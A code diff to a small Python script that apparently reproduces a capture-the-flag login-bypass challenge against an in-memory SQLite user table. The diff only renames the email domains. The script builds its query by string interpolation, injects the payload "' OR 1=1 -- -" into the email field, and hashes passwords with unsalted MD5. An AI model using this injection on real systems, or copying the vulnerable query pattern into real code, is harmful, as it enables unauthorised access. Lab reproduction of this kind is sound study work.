@@ -6,11 +6,11 @@ from jinja2 import Environment
 password_hash = hashlib.md5(b"superadministrator").hexdigest()
 conn = sqlite3.connect(":memory:")
 conn.execute("CREATE TABLE user (id INTEGER PRIMARY KEY, username TEXT, email TEXT, password TEXT)")
-conn.execute("INSERT INTO user VALUES (1, 'admin', 'admin@goodgames.htb', ?)", (password_hash,))
-conn.execute("INSERT INTO user VALUES (2, 'james', 'james@goodgames.htb', 'irrelevant')")
+conn.execute("INSERT INTO user VALUES (1, 'admin', 'admin@goodgames.trytopwn.test', ?)", (password_hash,))
+conn.execute("INSERT INTO user VALUES (2, 'james', 'james@goodgames.trytopwn.test', 'irrelevant')")
 
 # Mirrors the vulnerable login query in app/app.py.
-email = "admin@goodgames.htb' OR 1=1 -- -"
+email = "admin@goodgames.trytopwn.test' OR 1=1 -- -"
 query = (
     "SELECT id, username, email, password FROM user "
     f"WHERE email = '{email}' AND password = '{hashlib.md5(b'not-the-password').hexdigest()}'"
